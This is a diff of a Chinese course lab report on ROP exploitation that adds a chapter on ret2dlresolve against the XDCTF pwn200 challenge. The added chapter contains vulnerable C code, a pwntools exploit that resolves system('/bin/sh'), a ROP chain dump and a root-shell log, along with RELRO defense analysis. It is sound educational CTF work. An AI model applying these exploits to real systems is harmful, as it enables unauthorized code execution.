@@ -1,6 +1,6 @@
 ---
 title: "实验 2A：基于栈溢出的 ROP 利用"
-subtitle: "《软件与系统安全》技术报告 —— 6 道基础题 + 高级题 SROP"
+subtitle: "《软件与系统安全》技术报告 —— 6 道基础题 + 高级题 SROP + 高级题 ret2dlresolve"
 author: "于豪杰　中国科学院大学　学号 202628015059027"
 date: "2026 年 12 月"
 ---
@@ -17,16 +17,16 @@ date: "2026 年 12 月"
 课件第 5 页给出的 2A 要求是"完成给定的 ROP 攻击，写出 Writeup"，具体拆成两件事：
 
 1. **复现课堂上讲授的 4~5 种 ROP 利用**：课堂一共讲了 6 种（ret2text、ret2shellcode、ret2syscall、ret2libc1/2/3），本报告把这 6 种全部复现，比下限多做一题；
-2. **CTF-wiki 的中高级 ROP 利用任选一题，写出正文 4 页以上的报告**：本报告选择**高级 ROP 中的 SROP**（sigreturn-oriented programming），题目为 CTF-wiki 示例题、2016 年 360 春秋杯的 `smallest`，第 4 章即是这道题的完整 writeup，篇幅超过 4 页。
+2. **CTF-wiki 的中高级 ROP 利用任选一题，写出正文 4 页以上的报告**：要求是"任选一题"，本报告做了**两道高级题**——第 4 章 **SROP**（2016 年 360 春秋杯 `smallest`，13 页），第 5 章 **ret2dlresolve**（2015 XDCTF pwn200，三种 RELRO 变体对照），两章正文都远超 4 页。
 
-此外按课件第 115 页"技术分享建议"的要求，第 5 章专门给出方法论层面的复盘：先讲清赛题条件、`How` 比 `What` 重要、给出不同思路的比较，最后落到可复用的 best practice。
+此外按课件第 115 页"技术分享建议"的要求，第 6 章专门给出方法论层面的复盘：先讲清赛题条件、`How` 比 `What` 重要、给出不同思路的比较，最后落到可复用的 best practice。
 
 | 课件要求 | 本报告对应位置 | 验收证据 |
 |---|---|---|
 | 复现 4~5 种课堂 ROP | 第 3 章（6 道题） | `docs/evidence/*.log`，每道题一条真实 shell |
-| 中/高级 ROP 任选一题，正文 ≥4 页 | 第 4 章（SROP） | `docs/evidence/srop_smallest.log` |
+| 中/高级 ROP 任选一题，正文 ≥4 页 | 第 4 章（SROP）+ 第 5 章（ret2dlresolve） | `docs/evidence/srop_*.log`、`ret2dlresolve_*.log` |
 | 源码开源、Git 有完整提交记录 | 仓库地址见 1.4 | `git log`，按"环境 → 基础题 → SROP → 报告 → 视频"分步提交 |
-| 演示视频 | 提交包 `ex2A_play.mp4` | `media/ex2a.cast` 录制，7 道题一次跑通 |
+| 演示视频 | 提交包 `ex2A_play.mp4` | `media/ex2a.cast` 录制：6 道基础题 + ret2dlresolve（No/Partial/Full RELRO 对照）+ SROP 运行日志 |
 | 文档（PDF/DOCX） | 本文件 | `docs/report.md` 生成 |
 
 ## 1.2 复现清单
@@ -40,8 +40,10 @@ date: "2026 年 12 月"
 | 5 | ret2libc2 | 同上 | 先用 `gets` 写 `/bin/sh` 到 `.bss`，再 `system(buf2)` | 拿到 shell |
 | 6 | ret2libc3 | 同上，且无 `system`、无 `/bin/sh` | 泄漏 `puts` 地址算 libc base，二阶段拿 shell | 拿到 shell |
 | 7 | SROP：2016 360 春秋杯 `smallest` | NX / 无 Canary / 无 PIE / 408 字节静态 | `rt_sigreturn` 一次性装载全部寄存器 → `execve` | 拿到 shell |
+| 8 | ret2dlresolve：2015 XDCTF pwn200（No RELRO） | NX / 无 Canary / 无 PIE / No RELRO | 伪造符号表 + 重定位表，让链接器解析 `system` | 拿到 shell |
+| 9 | 同题 Partial / Full RELRO 变体 | 同上，仅 RELRO 不同 | Partial 可打、Full（`BIND_NOW`）失效 | Partial 成功 / Full 对照组 |
 
-七道题的攻击脚本都在 `exp/` 下，一道题一个文件，可以直接运行。
+上表 7 道题，加上第 5 章的 ret2dlresolve（3 种 RELRO 变体）与 4.8 节的 fuckup（静态分析），攻击脚本都在 `exp/` 下，一题一个文件，可以直接运行。
 
 另外，ctf-wiki 该页"题目"一栏给的 32 位 SROP 题 **DEFCON 2015 `fuckup`** 也做了静态分析与利用方案（见 4.8），但本机模拟层无法执行 `rt_sigreturn`，因此只到"方案"、没有"结果"。
 
@@ -673,7 +675,7 @@ pwntools 的 `SigreturnFrame()` 生成的 amd64 帧长 304 字节，关键字段
 
 ## 4.6 系统调用链：把多个 sigcontext 串起来
 
-`smallest` 只用了**一个** sigcontext 就结束：`execve` 一旦成功，进程镜像被替换，后面什么都不需要。但 SROP 真正的表达能力在"链"——当一个 frame 只能执行一条系统调用时，怎么把几条调用串起来完成一件事（先写内存、再改权限、最后执行）。
+`smallest` 实际用了**两个** sigcontext：第一个恢复寄存器以执行 `read`，第二个执行 `execve`。`execve` 成功后进程镜像被替换，因此不需要第三个 frame。但 SROP 还能把更多 frame 接成链，在一次利用中完成多次系统调用（例如先写内存、再改权限、最后执行）。
 
 ### 4.6.1 为什么一条 frame 只能做一件事
 
@@ -724,13 +726,13 @@ pwntools 的 `SigreturnFrame()` 生成的 amd64 帧长 304 字节，关键字段
 2. 第一段 `read` 把"第二段 frame + shellcode"一起写进 bss，所以第二段 frame 天然落在 bss+0x100；
 3. `mprotect` 把 bss 改成可执行（`7 = rwx`）之后，第三段才能 `execve` 它。这就是"为什么需要链"的标准答案：**单条 `execve` 只能执行已经可执行的东西**。
 
-### 4.6.4 为什么 `smallest` 不需要链
+### 4.6.4 为什么 `smallest` 不需要更长的链
 
 - 它的目的用一条 `execve` 就达到了；
 - 它没有可写段（见 2.4.1 的段表），"先写再改权限"的链在这里没有落脚点；
 - 它连 `pop rax` 都没有（4.3 节），"用 gadget 重设 eax"那条路也走不通。
 
-所以本题只能走"一条 frame + read 返回值触发"的最短路径。**链是 SROP 的能力上限，不是每道题都必须用到。**
+所以本题用两条 frame 完成 `read → execve`；`read` 的 15 字节返回值负责触发第二次 `rt_sigreturn`。它不需要额外的 `mprotect` 等系统调用。**更长的链是 SROP 的能力，不是每道题都必须用到。**
 
 ## 4.7 利用工具
 
@@ -824,13 +826,153 @@ EXIT_OK
 3. **编译期防护的组合拳仍然有效。** 本题全部保护里只要补上 `-fstack-protector-all`（Canary），第一段的覆盖就会失败；补上 PIE 会让硬编码地址失效；补上 `-z noexecstack` 对 SROP 无效（它本来就不执行栈），但能挡住 ret2shellcode。**没有单一机制能同时挡住 7 道题**，这正是 2A 把 6+1 道题放在一起讲的原因。
 4. **信息泄漏是很多攻击的起点。** 本题的第一段就是泄漏栈地址。任何能让攻击者读到栈/堆/库地址的 bug（格式化字符串、越界读、未初始化内存）都会把"需要猜"变成"精确计算"。
 
-# 5 方法论复盘
+# 5 高级题二：ret2dlresolve
+
+ctf-wiki 的 advanced-rop 下共有三个方向：`ret2dlresolve`、`ret2vdso`、`SROP`。第 4 章做完了 SROP，本章补上三者里理论最深的一个——**ret2dlresolve**：不泄漏 libc，而是**伪造一个符号，让动态链接器自己去解析 `system`**。
+
+本章题目是 ctf-wiki 该页 32 位例子用的 **2015 XDCTF pwn200**，附件在 `challenges/ret2dlresolve/`；同一份源码编了 No/Partial/Full RELRO 三个版本，正好把"这种攻击怕什么"也一起测了。
+
+## 5.1 赛题条件
+
+源码只有 15 行，漏洞和"缺什么"都写在里面：
+
+```c
+void vuln() {
+    char buf[100];
+    setbuf(stdin, buf);
+    read(0, buf, 256);          // 100 字节缓冲区读 256 字节 → 栈溢出
+}
+int main() {
+    char buf[100] = "Welcome to XDCTF2015~!\n";
+    setbuf(stdout, buf);
+    write(1, buf, strlen(buf));
+    vuln();
+    return 0;
+}
+```
+
+`vuln()` 里 `buf` 在 `ebp-0x6c`（反汇编 `lea eax,[ebp-0x6c]`），所以溢出偏移是 `0x6c+4 = 0x70`。程序的导入表里**只有三个函数**：`setbuf`、`read`、`write`——没有 `system`，也没有 `/bin/sh` 字符串。
+
+三个版本的差别只在链接选项：
+
+| 变体 | RELRO | Canary | NX | PIE | 能否 ret2dlresolve |
+|---|---|---|---|---|---|
+| `main_no_relro_32` | No RELRO | 无 | 开 | 无 | ✅ 可以（`.dynamic` 可写） |
+| `main_partial_relro_32` | Partial RELRO | 无 | 开 | 无 | ✅ 可以（借助 PLT0 / 假重定位） |
+| `main_full_relro_32` | Full RELRO（`BIND_NOW`） | 无 | 开 | 无 | ❌ 启动时全部绑定，没有"待解析"的符号 |
+
+`.rel.plt` 里有 5 条 `R_386_JUMP_SLOT`（`setbuf`/`read`/`strlen`/`__libc_start_main`/`write`），而 Full RELRO 版本多了 `BIND_NOW` 标记——这张表就是本章的"分水岭"。
+
+## 5.2 原理：延迟绑定与符号解析
+
+程序第一次调用 `read@plt` 时，PLT 里那条跳转还指向"下一条指令"，于是把**重定位项的偏移**压栈、跳到 `PLT0`，由 `PLT0` 调用动态链接器的：
+
+```text
+_dl_runtime_resolve(link_map, reloc_offset)
+```
+
+链接器拿到 `reloc_offset` 后，去三张表里查：
+
+| 表 | 动态段里的指针 | 作用 |
+|---|---|---|
+| 重定位表 `.rel.plt` | `DT_JMPREL` | 第 `reloc_offset` 项：`r_offset`（GOT 位置）、`r_info`（符号下标 + 类型） |
+| 符号表 `.dynsym` | `DT_SYMTAB` | 第 `r_info>>8` 项：`st_name`（名字在字符串表里的偏移） |
+| 字符串表 `.dynstr` | `DT_STRTAB` | 从 `st_name` 开始的那串字节，就是符号名 |
+
+然后它按名字去 libc 里找，把结果写进 `r_offset` 指向的 GOT 项，再跳过去执行。
+
+**关键点在于：链接器完全信任这三张表。** 它不校验"这个符号是不是程序真的导入过"，只看表里写的是什么名字。于是攻击者可以自己造一张表，写上一个程序从没导入过的名字——`system`。
+
+## 5.3 攻击思路：伪造三张表
+
+要骗过链接器，需要伪造三个东西，并把 `.dynamic` 里的三个指针指过去（No RELRO 下 `.dynamic` 是可写的）：
+
+| 伪造物 | 内容 | 要点 |
+|---|---|---|
+| 假 `.dynstr` | `"system\x00"` | 名字必须是目标函数 |
+| 假 `.dynsym` | 一项：`st_name` 指到 `"system"`、`st_info` 标成 `FUNC` | `st_value` 无所谓，链接器会重新解析 |
+| 假 `.rel.plt` | 一项：`r_offset` = 一个可写地址、`r_info` = 假符号下标，类型 `R_386_JUMP_SLOT` | 解析成功后 `system` 的地址会写进 `r_offset` |
+
+再加两个小件：把 `DT_STRTAB`/`DT_SYMTAB`/`DT_JMPREL` 改成假表的地址；在最后放一个 `"/bin/sh"` 作为参数。
+
+**三层 RELRO 的差别在这里体现得最清楚：**
+
+- **No RELRO**：`.dynamic` 可写，直接改三个指针，一次解析成功；
+- **Partial RELRO**：`.dynamic` 与 GOT 只读，但 `.rel.plt` 之后的区域仍可写，可以伪造重定位表、借 `PLT0` 走一遍解析（pwntools 的 `ret2dlresolve` 会自动处理这种情形）；
+- **Full RELRO**：`BIND_NOW` 让所有符号在启动时就解析完，`PLT0` 那条延迟绑定路径根本不会被走到，**这招直接失效**。
+
+## 5.4 利用实现
+
+用 pwntools 的 `Ret2dlresolvePayload`，它把"三张假表 + 跳板"打包成一段数据，并给出可以调的 ROP 链：
+
+```python
+dlresolve = Ret2dlresolvePayload(elf, symbol="system", args=["/bin/sh"])
+rop = ROP(elf)
+rop.read(0, dlresolve.data_addr, len(dlresolve.payload))  # 先读入伪造数据
+rop.ret2dlresolve(dlresolve)                              # 再让链接器解析 system
+sh.send(flat({0x70: rop.chain()}))
+sh.send(dlresolve.payload)
+```
+
+生成的链只有 36 字节，落在 `0x8049e00` 附近（`.bss`）：
+
+```text
+0x0000:        0x8048370 read(0, 0x8049e00)
+0x0004:        0x804862a <adjust @0x10> pop edi; pop ebp; ret
+0x0008:              0x0 arg0
+0x000c:        0x8049e00 arg1
+0x0010:        0x8048350 [plt_init] system(0x8049e24)
+0x0014:           0x1b18 [dlresolve index]
+0x0018:          b'gaaa' <return address>
+0x001c:        0x8049e24 arg0
+```
+
+`[plt_init]` 就是 `PLT0`，`0x1b18` 是伪造重定位项相对 `DT_JMPREL` 的偏移；解析完成后跳到 `system`，参数 `0x8049e24` 正是我们塞进去的 `"/bin/sh"`。
+
+## 5.5 结果
+
+| 变体 | 结果 | 说明 |
+|---|---|---|
+| No RELRO | ✅ 拿到 shell | `.dynamic` 可写，三张表一次改成 |
+| Partial RELRO | ✅ 拿到 shell | 借 `PLT0` 与假重定位表完成解析 |
+| Full RELRO | ❌ 未触发 | `BIND_NOW` 下没有延迟绑定路径 |
+
+```text
+[*] 保护：RELRO:      No RELRO | Stack:      No canary found | NX:         NX enabled | PIE:        No PIE (0x8048000) | Stripped:   No
+[*] read@plt = 0x8048370, write@plt = 0x80483a0, 溢出偏移 = 0x70
+[*] 伪造数据落在 0x8049e00，长度 44 字节
+[*] 第一阶段链长 36 字节：read 到 bss → 触发符号解析
+PWNED
+uid=0(root) gid=0(root) groups=0(root)
+EXIT_OK
+[✓] shell 取证成功
+```
+
+Full RELRO 版本会打印"Full RELRO 下 ret2dlresolve 不可用（这是对照组）"后退出——这不是失败，而是对照组该有的结果。
+
+## 5.6 与 ret2libc 的比较、以及防御
+
+| 维度 | ret2libc（第 3 章） | ret2dlresolve（本章） |
+|---|---|---|
+| 需要先泄漏 libc 地址 | 需要（除 ret2libc1 这种"system 在程序里"的特例） | **不需要** |
+| 依赖什么 | 程序里有 `system@plt` 或能算 libc base | 延迟绑定机制还在（非 Full RELRO） |
+| 受 RELRO 影响 | Full RELRO 只是让 GOT 只读，`system` 仍可调 | Full RELRO **直接失效** |
+| 稳定度 | 高（泄漏一次即可） | 中（伪造的表必须完全对齐：偏移、对齐、类型） |
+| 报告里的位置 | 3.4–3.6 | 5.5 |
+
+**防御上，Full RELRO + `BIND_NOW` 是唯一"精准针对"这个技巧的手段**：它不阻止你溢出，也不阻止你 ROP，只是让"链接器替我解析一个任意名字"这件事不再可能。这也解释了一个常见现象——现代发行版默认开启 Full RELRO，于是 ret2dlresolve 在真实目标上越来越少见到，但在 CTF 与老系统里仍然是必须掌握的一条路。
+
+补充两点：
+1. 静态链接程序完全没有动态解析过程，这招不适用；
+2. Partial RELRO 下 pwntools 能自动处理，但手工实现需要额外处理 GOT 只读的问题（先改 GOT 里某项，或借已有的解析结果），这也是 ctf-wiki 在 Partial RELRO 例子之后还给了多份 `stage*.py` 的原因。
+
+# 6 方法论复盘
 
 课件第 115 页给了三条技术分享建议：先描述好赛题条件、`How` 比 `What` 重要、要有不同思路的比较和 best practice。下面按这三条来。
 
 ## 5.1 拿到一个二进制之后的固定流程
 
-七道题走下来，流程高度一致，可以固化成 7 步：
+九道题（6 道基础 + SROP + ret2dlresolve 三种变体）走下来，流程高度一致，可以固化成 7 步：
 
 1. **认环境**：`file` / `readelf -h`，确认位数、静态还是动态、有没有 libc 附件；
 2. **看保护**：`checksec`，把 RELRO / Canary / NX / PIE / ASLR 五项写成一行结论；
@@ -869,7 +1011,7 @@ EXIT_OK
 
 ## 5.4 Best practice 清单
 
-七道题之后，留下这几条可复用的习惯：
+这些题走完，留下这几条可复用的习惯：
 
 1. **偏移用 gdb 实测，不用别人的注释。** 同一个源码在不同编译选项下，`ebp - buf` 可能不同；本题的 `and esp,-16` 更是让"同一个 `main`"两次进入有两个偏移。
 2. **地址从 ELF 里解析，关键常量加断言。** 脚本里 `need("system@plt", x, 0x8048490)` 这样的断言，既验证了理解，又保证换题时立刻失败而不是悄悄跑偏。
@@ -878,7 +1020,7 @@ EXIT_OK
 5. **环境本身是实验的一部分。** 记录清楚 qemu/Rosetta 的差异、libc 版本、内核版本，别人才能复现；这比"我这边能跑"有价值得多。
 6. **给失败留位置。** 报告里保留了对齐坑、`sigcontext` 长度坑的排查过程——这些恰恰是这道题最有信息量的部分。
 
-# 6 参考资料
+# 7 参考资料
 
 1. CTF Wiki，*基本 ROP*：https://ctf-wiki.org/pwn/linux/user-mode/stackoverflow/x86/basic-rop/
 2. CTF Wiki，*中级 ROP*：https://ctf-wiki.org/pwn/linux/user-mode/stackoverflow/x86/medium-rop/
@@ -966,6 +1108,11 @@ sh.send(p64(SYSCALL_RET) + b"\x00" * 7)
 ./env/run.sh python3 exp/ret2libc2.py
 ./env/run.sh python3 exp/ret2libc3.py
 
+# 高级题二：ret2dlresolve（三种 RELRO 变体）
+./env/run.sh python3 exp/ret2dlresolve.py no-relro
+./env/run.sh python3 exp/ret2dlresolve.py partial
+./env/run.sh python3 exp/ret2dlresolve.py full      # 对照组：Full RELRO 下不可用
+
 # 4. 实测 buf 到 ebp 的偏移
 ./env/gdb_offset.sh
 
@@ -975,8 +1122,7 @@ python3 exp/srop_smallest.py
 # 6. 重新生成报告插图
 python3 docs/make_figures.py
 
-# 7. 录制演示视频
-asciinema record --overwrite --command "bash media/demo.sh" media/ex2a.cast
-agg --font-family "Menlo, PingFang SC" --font-size 15 media/ex2a.cast media/ex2a.gif
-ffmpeg -y -i media/ex2a.gif -movflags +faststart -pix_fmt yuv420p media/ex2a_play.mp4
+# 7. 录制演示视频并生成字幕版 MP4
+# 第 12 步展示在原生 x86_64 Linux 上采集的 SROP 运行日志，非本机现场执行
+./media/make_video.sh
 ```
